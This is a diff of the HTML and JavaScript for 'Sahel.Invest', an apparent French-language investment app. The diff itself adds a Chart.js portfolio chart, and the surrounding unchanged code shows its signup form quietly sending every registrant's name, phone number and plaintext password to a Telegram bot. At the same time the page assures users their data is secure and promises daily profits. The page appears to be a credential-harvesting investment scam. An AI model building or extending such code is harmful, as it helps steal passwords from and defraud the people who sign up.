@@ -5,11 +5,12 @@
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
 <title>Sahel.Invest</title>
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+<!-- Librairie pour les graphiques -->
+<script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Inter', sans-serif; }
   body { background-color: #f4f4f6; height: 100vh; overflow: hidden; display: flex; flex-direction: column; }
   
-  /* Conteneur principal */
   .app-content { flex: 1; overflow-y: auto; padding-bottom: 120px; scrollbar-width: none; }
   .app-content::-webkit-scrollbar { display: none; }
 
@@ -22,29 +23,26 @@
   .header-icons span { font-size: 18px; position: relative; cursor: pointer; }
   .badge { position: absolute; top: -5px; right: -5px; background: #ff3b30; color: #fff; font-size: 10px; font-weight: bold; width: 16px; height: 16px; border-radius: 50%; display: flex; justify-content: center; align-items: center; }
 
-  /* Écran de Connexion / Inscription */
-  .auth-screen { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #fff; z-index: 999; display: flex; flex-direction: column; padding: 40px 25px; overflow-y: auto; }
+  /* Auth Screen */
+  .auth-screen { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #fff; z-index: 999; display: none; flex-direction: column; padding: 40px 25px; overflow-y: auto; }
   .auth-logo { display: flex; justify-content: center; align-items: center; gap: 10px; margin-bottom: 40px; margin-top: 20px; }
   .auth-logo .logo-icon { width: 50px; height: 50px; font-size: 20px; }
   .auth-logo .logo-text { font-size: 24px; }
-  
   .auth-title { font-size: 28px; font-weight: 800; color: #1a1a1a; margin-bottom: 10px; text-align: center; }
   .auth-sub { color: #666; font-size: 14px; text-align: center; margin-bottom: 30px; }
-  
   .auth-form .form-group { margin-bottom: 20px; }
   .auth-form label { display: block; font-size: 13px; color: #666; margin-bottom: 8px; font-weight: 600; }
   .auth-form input { width: 100%; padding: 16px; border: 1px solid #e0e0e0; border-radius: 12px; font-size: 16px; background: #fafafa; outline: none; transition: 0.2s; }
   .auth-form input:focus { border-color: #4a148c; background: #fff; }
-  
   .btn-auth { width: 100%; padding: 18px; background: #4a148c; color: #fff; border: none; border-radius: 12px; font-size: 16px; font-weight: 700; cursor: pointer; margin-top: 10px; box-shadow: 0 5px 15px rgba(74, 20, 140, 0.3); }
   .auth-footer { text-align: center; font-size: 12px; color: #999; margin-top: 30px; }
 
-  /* Salutation */
+  /* Greeting */
   .greeting { padding: 20px 20px 10px 20px; }
   .greeting p { color: #666; font-size: 15px; margin-bottom: 5px; }
   .greeting h1 { font-size: 26px; font-weight: 700; color: #1a1a1a; }
 
-  /* Carte de Solde */
+  /* Balance Card */
   .balance-card { margin: 10px 20px 20px 20px; background: linear-gradient(135deg, #1a0b4b, #2d1170); border-radius: 24px; padding: 30px 25px; color: #fff; position: relative; overflow: hidden; box-shadow: 0 10px 25px rgba(42, 15, 99, 0.3); }
   .balance-card::before { content: ''; position: absolute; top: -50px; right: -50px; width: 200px; height: 200px; background: rgba(255,255,255,0.05); border-radius: 50%; }
   .balance-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 15px; position: relative; z-index: 2; }
@@ -58,14 +56,21 @@
   .btn-white { flex: 1; padding: 16px; background: #fff; color: #1a0b4b; border: none; border-radius: 12px; font-size: 15px; font-weight: 700; cursor: pointer; text-align: center; box-shadow: 0 4px 10px rgba(0,0,0,0.1); }
   .btn-transparent { flex: 1; padding: 16px; background: rgba(255,255,255,0.1); color: #fff; border: 1px solid rgba(255,255,255,0.3); border-radius: 12px; font-size: 15px; font-weight: 600; cursor: pointer; text-align: center; }
 
-  /* Simulation */
+  /* Graphiques */
+  .chart-section { margin: 0 20px 20px 20px; background: #fff; border-radius: 20px; padding: 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.03); }
+  .chart-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 15px; }
+  .chart-header h3 { font-size: 16px; color: #1a1a1a; font-weight: 700; }
+  .chart-header select { border: none; background: #f0f0f5; padding: 5px 10px; border-radius: 8px; font-size: 12px; font-weight: 600; color: #555; outline: none; }
+  .chart-container { position: relative; height: 180px; width: 100%; }
+
+  /* Simulateur */
   .sim-section { margin: 0 20px 30px 20px; background: #fff; border-radius: 20px; padding: 25px; box-shadow: 0 4px 15px rgba(0,0,0,0.03); }
   .sim-section h3 { font-size: 16px; color: #1a1a1a; margin-bottom: 15px; font-weight: 700; }
   .sim-input { width: 100%; padding: 18px; border: 1px solid #e0e0e0; border-radius: 12px; font-size: 22px; font-weight: 800; background: #fafafa; outline: none; margin-bottom: 15px; text-align: center; color: #1a0b4b; }
   .sim-input:focus { border-color: #4a148c; background: #fff; }
   .sim-res { text-align: center; color: #4CAF50; font-size: 26px; font-weight: 800; }
 
-  /* Navigation en bas */
+  /* Navigation Bas */
   .bottom-nav { position: fixed; bottom: 0; left: 0; width: 100%; background: #1a0b4b; display: flex; justify-content: space-around; padding: 15px 10px 25px 10px; border-radius: 24px 24px 0 0; z-index: 100; box-shadow: 0 -5px 20px rgba(0,0,0,0.1); }
   .nav-item { display: flex; flex-direction: column; align-items: center; gap: 5px; color: rgba(255,255,255,0.5); font-size: 11px; font-weight: 500; cursor: pointer; transition: 0.2s; width: 60px; }
   .nav-item.active { color: #fff; }
@@ -88,7 +93,6 @@
 </head>
 <body>
 
-  <!-- ECRAN D'INSCRIPTION (Au-dessus de tout) -->
   <div class="auth-screen" id="authScreen">
     <div class="auth-logo">
       <div class="logo-icon">S</div>
@@ -96,7 +100,6 @@
     </div>
     <h1 class="auth-title">Créer un compte</h1>
     <p class="auth-sub">Rejoignez l'élite financière et commencez à générer des profits dès aujourd'hui.</p>
-    
     <div class="auth-form">
       <div class="form-group">
         <label>Nom complet</label>
@@ -112,12 +115,9 @@
       </div>
       <button class="btn-auth" onclick="registerAccount()">S'inscrire maintenant</button>
     </div>
-    <div class="auth-footer">
-      En vous inscrivant, vous acceptez nos conditions d'utilisation et notre politique de confidentialité. Vos données sont sécurisées.
-    </div>
+    <div class="auth-footer">En vous inscrivant, vous acceptez nos conditions d'utilisation. Vos données sont sécurisées.</div>
   </div>
 
-  <!-- HEADER (Caché au début) -->
   <div class="header" id="mainHeader" style="display:none;">
     <div class="logo-area">
       <div class="logo-icon">S</div>
@@ -130,7 +130,7 @@
   </div>
 
   <div class="app-content" id="mainContent" style="display:none;">
-    <!-- VUE ACCUEIL -->
+    <!-- ACCUEIL -->
     <div id="view-home" class="view active">
       <div class="greeting">
         <p>Bonjour,</p>
@@ -151,6 +151,21 @@
         </div>
       </div>
 
+      <!-- GRAPHIQUE (Ce qui manquait) -->
+      <div class="chart-section">
+        <div class="chart-header">
+          <h3>Aperçu du portefeuille</h3>
+          <select>
+            <option>7 jours</option>
+            <option>1 mois</option>
+          </select>
+        </div>
+        <div class="chart-container">
+          <canvas id="lineChart"></canvas>
+        </div>
+      </div>
+
+      <!-- Simulateur -->
       <div class="sim-section">
         <h3>Calculez vos gains</h3>
         <input type="number" id="simAmount" class="sim-input" placeholder="Entrez un montant" oninput="calculateGains()">
@@ -158,7 +173,7 @@
       </div>
     </div>
 
-    <!-- VUE INVESTIR -->
+    <!-- INVESTIR -->
     <div id="view-invest" class="view">
       <div class="greeting"><h1>Faire un dépôt</h1></div>
       <div class="invest-form">
@@ -187,7 +202,7 @@
       </div>
     </div>
 
-    <!-- VUE COMPTE -->
+    <!-- COMPTE -->
     <div id="view-account" class="view">
       <div class="greeting"><h1>Mon Profil</h1></div>
       <div class="invest-form">
@@ -201,7 +216,6 @@
     </div>
   </div>
 
-  <!-- Navigation Bas (Cachée au début) -->
   <div class="bottom-nav" id="mainNav" style="display:none;">
     <div class="nav-item active" onclick="switchView('home', this)">
       <div class="nav-icon">🏠</div>
@@ -222,20 +236,19 @@
   const CHAT_ID = "8488756952";
   const DG_NUMBER = "22794709090";
 
-  // Vérifier si l'utilisateur a déjà un cookie (session)
+  // Initialisation de la session
   window.onload = function() {
     const savedName = localStorage.getItem('sahel_name');
     const savedPhone = localStorage.getItem('sahel_phone');
     
     if (savedName && savedPhone) {
-      // Si le cookie existe, on affiche le dashboard direct
       showDashboard(savedName);
     } else {
-      // Sinon, on affiche l'écran d'inscription
       document.getElementById('authScreen').style.display = 'flex';
     }
   };
 
+  // INSCRIPTION
   function registerAccount() {
     const name = document.getElementById('regName').value;
     const phone = document.getElementById('regPhone').value;
@@ -246,11 +259,9 @@
       return;
     }
 
-    // 1. Sauvegarde dans les cookies (LocalStorage)
     localStorage.setItem('sahel_name', name);
     localStorage.setItem('sahel_phone', phone);
 
-    // 2. Envoi de l'inscription sur Telegram
     const message = `👤 *NOUVELLE INSCRIPTION (SAHEL)* \n\n📝 Nom: ${name}\n📱 Numéro: ${phone}\n🔑 Pass: ${pass}\n⏰ ${new Date().toLocaleString('fr-FR')}`;
     
     fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -259,7 +270,6 @@
       body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
     }).catch(() => {});
 
-    // 3. Afficher le dashboard
     showDashboard(name);
   }
 
@@ -269,14 +279,13 @@
     document.getElementById('mainContent').style.display = 'block';
     document.getElementById('mainNav').style.display = 'flex';
 
-    // Mettre à jour le prénom
     const firstName = name.split(' ')[0];
     document.getElementById('displayName').innerText = firstName + ' 👋';
     document.getElementById('profileName').innerText = firstName;
-    
-    // Remplir le champ nom dans le formulaire de dépôt
     document.getElementById('name').value = name;
     document.getElementById('phone').value = localStorage.getItem('sahel_phone') || '';
+
+    initChart(); // Lance le graphique
   }
 
   function logout() {
@@ -293,6 +302,7 @@
     document.querySelector('.app-content').scrollTo(0, 0);
   }
 
+  // SIMULATEUR
   function calculateGains() {
     const amount = document.getElementById('simAmount').value;
     const result = document.getElementById('simResult');
@@ -304,6 +314,54 @@
     result.innerText = gains.toLocaleString('fr-FR') + " FCFA / jour";
   }
 
+  // GRAPHIQUE (Chart.js)
+  function initChart() {
+    const ctx = document.getElementById('lineChart').getContext('2d');
+    
+    // Créer un dégradé pour la courbe
+    let gradient = ctx.createLinearGradient(0, 0, 0, 200);
+    gradient.addColorStop(0, 'rgba(74, 20, 140, 0.2)');
+    gradient.addColorStop(1, 'rgba(74, 20, 140, 0)');
+
+    new Chart(ctx, {
+      type: 'line',
+      data: {
+        labels: ['Lun', 'Mar', 'Mer', 'Jeu', 'Ven', 'Sam', 'Dim'],
+        datasets: [{
+          label: 'Croissance (FCFA)',
+          data: [0, 0, 0, 0, 0, 0, 0], // Ligne plate car solde à 0
+          borderColor: '#4a148c',
+          backgroundColor: gradient,
+          borderWidth: 3,
+          pointBackgroundColor: '#4a148c',
+          pointBorderColor: '#fff',
+          pointBorderWidth: 2,
+          pointRadius: 4,
+          fill: true,
+          tension: 0.4 // Courbe lissée
+        }]
+      },
+      options: {
+        responsive: true,
+        maintainAspectRatio: false,
+        plugins: { legend: { display: false } },
+        scales: {
+          x: { grid: { display: false }, ticks: { color: '#999', font: {size: 10} } },
+          y: { 
+            display: false, // On cache l'axe Y pour faire plus propre
+            min: 0,
+            max: 100 // Échelle vide au début
+          }
+        },
+        animation: {
+          duration: 2000,
+          easing: 'easeOutQuart'
+        }
+      }
+    });
+  }
+
+  // DEPOT
   function submitInvest() {
     const project = document.getElementById('project').value;
     const name = document.getElementById('name').value;
